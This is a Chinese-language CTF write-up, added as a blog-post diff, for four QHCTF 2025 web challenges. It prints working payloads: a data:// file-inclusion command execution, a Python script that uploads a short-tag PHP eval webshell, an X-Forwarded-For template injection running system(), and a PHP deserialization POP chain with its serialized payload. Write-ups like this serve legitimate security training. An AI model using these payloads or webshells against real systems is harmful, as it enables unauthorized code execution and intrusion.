@@ -1,0 +1,47 @@
+{
+  "title": "启航杯",
+  "date": "2025-01-26T18:08:36+08:00",
+  "lastmod": "2025-05-07T23:45:40+08:00",
+  "draft": false,
+  "url": "/2025/01/26/启航杯/",
+  "wordpress_id": 265,
+  "wordpress_source": "https://sun1028.top/2025/01/26/%e5%90%af%e8%88%aa%e6%9d%af/",
+  "description": "WEB Easy_include 进入题目就是源码，命令执行，看着像是ctfshow的一个原题 include […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">WEB</h2>
+<h3 class="wp-block-heading">Easy_include</h3>
+<p class="wp-block-paragraph">进入题目就是源码，命令执行，看着像是ctfshow的一个原题</p>
+<p class="wp-block-paragraph">include文件包含</p>
+<p class="wp-block-paragraph">直接用payload，data数据流读</p>
+<pre class="wp-block-preformatted">?file=data://text/plain,&lt;?=system('tac fl*');?&gt;</pre>
+<p class="wp-block-paragraph">查看源码得到flag</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250125182355663.png"><img alt="" class="wp-image-266" data-original="/wp-content/uploads/2025/01/image-20250125182355663.png" decoding="async" height="213" loading="lazy" sizes="auto, (max-width: 651px) 100vw, 651px" src="/wp-content/uploads/2025/01/image-20250125182355663.png" width="651"/></div></figure>
+<h3 class="wp-block-heading">PCREMagic</h3>
+<p class="wp-block-paragraph">源码：</p>
+<pre class="wp-block-preformatted"> &lt;?php<br/>function is_php($data){<br/>     return preg_match('/&lt;\?php.*?eval.*?\(.*?\).*?\?&gt;/is', $data);<br/>}<br/>​<br/>if(empty($_FILES)) {<br/>    die(show_source(__FILE__));<br/>}<br/>​<br/>$user_dir = 'data/' . md5($_SERVER['REMOTE_ADDR']);<br/>$data = file_get_contents($_FILES['file']['tmp_name']);<br/>if (is_php($data)) {<br/>    echo "bad request";<br/>} else {<br/>    if (!is_dir($user_dir)) {<br/>        mkdir($user_dir, 0755, true);<br/>    }<br/>    $path = $user_dir . '/' . random_int(0, 10) . '.php';<br/>    move_uploaded_file($_FILES['file']['tmp_name'], $path);<br/>​<br/>    header("Location: $path", true, 303);<br/>    exit;<br/>}<br/>?&gt; 1</pre>
+<p class="wp-block-paragraph">php短标签绕过，写个简单的脚本传个木马</p>
+<pre class="wp-block-preformatted">import requests<br/>url = 'http://challenge.qihangcup.cn:33842/'<br/>file = {'file': ('1.php', '&lt;?=eval($_POST[1]);?&gt;', 'images/png')}<br/>res = requests.post(url, files=file, allow_redirects=False)<br/>print(f"路径: {url}{res.headers['Location']} ,木马为：1")</pre>
+<p class="wp-block-paragraph">用蚁剑连接，成功得到flag</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/1c754e3a475a8d6ceab592499fd7ddd.png"><img alt="" class="wp-image-267" data-original="/wp-content/uploads/2025/01/1c754e3a475a8d6ceab592499fd7ddd.png" decoding="async" height="356" loading="lazy" sizes="auto, (max-width: 709px) 100vw, 709px" src="/wp-content/uploads/2025/01/1c754e3a475a8d6ceab592499fd7ddd.png" width="709"/></div></figure>
+<h3 class="wp-block-heading">Web_IP</h3>
+<p class="wp-block-paragraph">进入题目，点到flag，发现出现说明我的ip</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250125182648969-1024x315.png"><img alt="" class="wp-image-268" data-original="/wp-content/uploads/2025/01/image-20250125182648969-1024x315.png" decoding="async" height="315" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/01/image-20250125182648969-1024x315.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">简单试一下xff注入，本地没反应</p>
+<p class="wp-block-paragraph">试试其他的，发现存在xff的模版注入，payload：</p>
+<pre class="wp-block-preformatted">X-Forwarded-For: {system('cat /flag')}</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250125182946663-1024x496.png"><img alt="" class="wp-image-269" data-original="/wp-content/uploads/2025/01/image-20250125182946663-1024x496.png" decoding="async" height="496" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/01/image-20250125182946663-1024x496.png" width="1024"/></div></figure>
+<h3 class="wp-block-heading">Web_pop</h3>
+<pre class="wp-block-preformatted">源码：<br/>&lt;?php <br/>error_reporting(0); <br/>highlight_file(__FILE__); <br/>class Start{ <br/>    public $name; <br/>    protected $func; <br/>  <br/>    public function __destruct() <br/>    { <br/>        echo "Welcome to QHCTF 2025, ".$this-&gt;name; <br/>    } <br/>  <br/>    public function __isset($var) <br/>    { <br/>        ($this-&gt;func)(); <br/>    } <br/>} <br/>  <br/>class Sec{ <br/>    private $obj; <br/>    private $var; <br/>  <br/>    public function __toString() <br/>    { <br/>        $this-&gt;obj-&gt;check($this-&gt;var); <br/>        return "CTFers"; <br/>    } <br/>  <br/>    public function __invoke() <br/>    { <br/>        echo file_get_contents('/flag'); <br/>    } <br/>} <br/>  <br/>class Easy{ <br/>    public $cla; <br/>  <br/>    public function __call($fun, $var) <br/>    { <br/>        $this-&gt;cla = clone $var[0]; <br/>    } <br/>} <br/>  <br/>class eeee{ <br/>    public $obj; <br/>  <br/>    public function __clone() <br/>    { <br/>        if(isset($this-&gt;obj-&gt;cmd)){ <br/>            echo "success"; <br/>        } <br/>    } <br/>} <br/>  <br/>if(isset($_POST['pop'])){ <br/>    unserialize($_POST['pop']); <br/>} QHCTF{6b08f149-a56f-47a3-a75d-2d10d69e0a37} Welcome to QHCTF 2025, CTFersWelcome to QHCTF 2025, </pre>
+<p class="wp-block-paragraph">分析pop链，最后要触发__invoke魔术方法才能出flag</p>
+<p class="wp-block-paragraph">脚本：</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>class Start{<br/>    public $name;<br/>    protected $func;<br/>    public function __construct($aa)<br/>    {<br/>        $this-&gt;func = $aa;<br/>    }<br/>}<br/>class Sec{<br/>    private $obj;<br/>    private $var;<br/>    public function __construct($aa, $bb)<br/>    {<br/>        $this-&gt;obj = $aa;<br/>        $this-&gt;var = $bb;<br/>    }<br/>}<br/>class Easy{<br/>    public $cla;<br/>}<br/>class eeee{<br/>    public $obj;<br/>    public function __construct()<br/>    {<br/>        $this-&gt;obj = new Start(new Sec(0,0));<br/>    }<br/>}<br/>$a = new Start(0);<br/>$a-&gt;name = new Sec(new Easy(), new eeee());<br/>echo urlencode(serialize($a));</pre>
+<p class="wp-block-paragraph">pop利用post传参</p>
+<pre class="wp-block-preformatted">pop=O%3A5%3A%22Start%22%3A2%3A%7Bs%3A4%3A%22name%22%3BO%3A3%3A%22Sec%22%3A2%3A%7Bs%3A8%3A%22%00Sec%00obj%22%3BO%3A4%3A%22Easy%22%3A1%3A%7Bs%3A3%3A%22cla%22%3BN%3B%7Ds%3A8%3A%22%00Sec%00var%22%3BO%3A4%3A%22eeee%22%3A1%3A%7Bs%3A3%3A%22obj%22%3BO%3A5%3A%22Start%22%3A2%3A%7Bs%3A4%3A%22name%22%3BN%3Bs%3A7%3A%22%00%2A%00func%22%3BO%3A3%3A%22Sec%22%3A2%3A%7Bs%3A8%3A%22%00Sec%00obj%22%3Bi%3A0%3Bs%3A8%3A%22%00Sec%00var%22%3Bi%3A0%3B%7D%7D%7D%7Ds%3A7%3A%22%00%2A%00func%22%3Bi%3A0%3B%7D</pre>
+<p class="wp-block-paragraph">得到flag</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250125183502211-1024x373.png"><img alt="" class="wp-image-270" data-original="/wp-content/uploads/2025/01/image-20250125183502211-1024x373.png" decoding="async" height="373" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/01/image-20250125183502211-1024x373.png" width="1024"/></div></figure>
+
